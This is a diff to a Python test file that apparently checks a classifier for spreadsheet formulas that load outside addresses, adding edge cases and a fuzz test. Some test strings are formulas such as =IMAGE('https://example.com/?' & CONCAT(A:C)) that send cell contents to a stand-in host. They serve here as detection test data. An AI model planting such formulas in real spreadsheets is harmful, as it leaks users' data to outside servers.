@@ -6,6 +6,7 @@ No key and no network: python3 -m unittest discover -s <this folder>
 
 import json
 import os
+import random
 import re
 import shutil
 import subprocess
@@ -21,7 +22,7 @@ HERE = Path(__file__).parent
 sys.dont_write_bytecode = True
 shutil.rmtree(HERE / "__pycache__", ignore_errors=True)  # Python wrote this file's own before it ran.
 sys.path.insert(0, str(HERE))
-from content import LOADS, PLAIN, READS, formula_kind, text_kind  # noqa: E402
+from content import CALCULATING, LOADING, LOADS, PLAIN, READS, formula_kind, text_kind  # noqa: E402
 
 # A formula that loads a fixed address, one that also sends a cell, and one that only calculates.
 FIXED = '=IMAGE("https://example.com/logo.png")'
@@ -230,7 +231,14 @@ class Scripts(StandIn):
             '=IMAGE("https://example.com/?" & CONCAT(1:9))',
             '=IMAGE("https://example.com/?" & CONCAT(A:C))',
             # A colon that names no range is a part that the script does not know.
-            '=IMAGE("https://example.com/"):A1',
+            '=IMAGE("https://example.com/"):IMAGE("https://example.com/")',
+            # A reference to columns does not take the first letters of a name that is not listed.
+            '=A:SUMIF("https://example.com/?" & A1)',
+            '=A:GETCONCAT("https://example.com/")',
+            '=SUM(1:9IF(1, 2))',
+            # A short name behind a colon is a function, and not the end of a range.
+            '=A:GET("https://example.com/")',
+            "=A1:SUM1(2)",
             # The names on both sides of a text do not join into `SUM`.
             '=SU""M(A1)',
             # A quote that does not end hides the rest.
@@ -246,6 +254,26 @@ class Scripts(StandIn):
             with self.subTest(text):
                 self.assertEqual(text_kind(text), READS)
         self.assertEqual(formula_kind(SENDS), READS)
+
+    def test_random_formulas_agree_with_a_second_reader(self):
+        """A second, simpler reader finds every name in front of a bracket. The check may be stricter
+        than this reader, and never looser."""
+        parts = "SUM IF IMAGE IMPORT GET CONCAT A1 $B$2 1:9 A:C A S U M I F 1 9 ( ) , : & $ . _ TRUE + *".split()
+        parts += [" ", '"x"', '"']
+        pick = random.Random(7)
+        for _ in range(30000):
+            cell = "=" + "".join(pick.choice(parts) for _ in range(pick.randint(1, 9)))
+            kind = formula_kind(cell)
+            if kind == READS:
+                continue
+            rest = re.sub(r'"(?:[^"]|"")*"', " ", cell[1:])
+            self.assertNotIn('"', rest, cell)
+            words = [(found.group().upper(), rest[found.end() :].lstrip(" ")[:1] == "(") for found in re.finditer(r"[\w.$]+", rest)]
+            called = {word for word, call in words if call}
+            self.assertLessEqual(called, CALCULATING | (LOADING if kind == LOADS else set()), cell)
+            if kind == LOADS:
+                named = [word for word, call in words if not call and re.search("[A-Z]", word) and word not in ("TRUE", "FALSE")]
+                self.assertEqual((named, ":" in rest), ([], False), cell)
 
     def test_a_formula_that_loads_an_address_needs_public_data(self):
         public, readers = {"audience": {"contains": "public"}}, ["@files:file/F-1/readers"]
